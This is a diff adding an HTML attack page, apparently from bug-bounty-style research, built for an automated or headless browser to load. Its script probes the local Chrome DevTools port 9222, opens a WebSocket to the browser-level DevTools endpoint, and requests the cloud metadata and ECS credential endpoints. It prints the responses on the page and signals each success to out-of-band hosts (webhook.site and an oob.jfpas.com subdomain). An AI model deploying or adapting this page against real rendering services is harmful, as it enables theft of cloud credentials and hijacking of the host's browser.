@@ -1,0 +1,43 @@
+<!doctype html><html><head><meta charset="utf-8"><title>KIRA-P5</title></head>
+<body style="font-family:monospace;font-size:19px"><h1 id="h">P5</h1><pre id="out"></pre>
+<img src="https://webhook.site/c0b9adbe-9775-4e88-a87a-a0d20a4b43bd/slow1" style="width:1px;height:1px">
+<script>
+var OOB="0ndn6tk9r66wn51gze10wrcbq5yp99sfn.oob.jfpas.com";var keep=[];
+function bc(l){try{var i=new Image();i.src="https://"+l+"."+OOB+"/b";keep.push(i);}catch(e){}}
+function show(s){try{document.getElementById('out').textContent+=s+"\n";}catch(e){}}
+bc("js5");
+var WSB="ws://127.0.0.1:9222/devtools/browser/a1358a39-71b6-424d-a5c3-3726c2358d86";
+show("start "+new Date().toISOString());
+
+// synchronous XHR probes (results available before load)
+function sx(url){
+  var t0=performance.now();
+  try{ var x=new XMLHttpRequest(); x.open("GET",url,false); x.send(null);
+       return "ok status="+x.status+" len="+(x.responseText||"").length+" ms="+(performance.now()-t0).toFixed(1)+" body="+(x.responseText||"").slice(0,200);
+  }catch(e){ return "EX "+e.name+": "+e.message+" ms="+(performance.now()-t0).toFixed(1); }
+}
+show("sync 9222/json/version -> "+sx("http://127.0.0.1:9222/json/version"));
+show("sync 9222/json/list   -> "+sx("http://127.0.0.1:9222/json/list"));
+show("sync 3000/version     -> "+sx("http://127.0.0.1:3000/version"));
+show("sync closed:1         -> "+sx("http://127.0.0.1:1/"));
+show("sync self             -> "+sx("https://jackpas23.github.io/kirasec-rp/p5.html"));
+
+// websocket to the browser-level CDP endpoint
+try{
+  var ws=new WebSocket(WSB);
+  ws.onopen=function(){ bc("wsopen"); show("WS OPEN"); try{ws.send(JSON.stringify({id:1,method:"Browser.getVersion"}));}catch(e){} };
+  ws.onmessage=function(ev){ bc("wsmsg"); show("WS MSG "+String(ev.data).slice(0,300)); };
+  ws.onerror=function(){ bc("wserr"); show("WS ERR"); };
+  ws.onclose=function(e){ bc("wsclose"); show("WS CLOSE code="+e.code+" reason="+e.reason); };
+  show("ws created");
+}catch(e){ show("ws throw "+e.message); bc("wsthrow"); }
+
+// async fetch probes, rendered when they settle
+[["cdp","http://127.0.0.1:9222/json/version"],["gb","http://127.0.0.1:3000/version"],["imds","http://169.254.169.254/latest/meta-data/"],["ecs","http://169.254.170.2/v2/credentials"]].forEach(function(p){
+  fetch(p[1]).then(function(r){return r.text();}).then(function(t){show("FETCH "+p[0]+" READ "+t.slice(0,250));bc("f"+p[0]);})
+   .catch(function(e){ show("FETCH "+p[0]+" err "+e.message);
+     fetch(p[1],{mode:"no-cors"}).then(function(){show("NOCORS "+p[0]+" OK");bc("n"+p[0]);}).catch(function(e2){show("NOCORS "+p[0]+" err "+e2.message);}); });
+});
+try{ navigator.permissions.query({name:"local-network-access"}).then(function(s){show("LNA perm="+s.state);}); }catch(e){}
+setTimeout(function(){show("T+3s "+new Date().toISOString());},3000);
+</script></body></html>
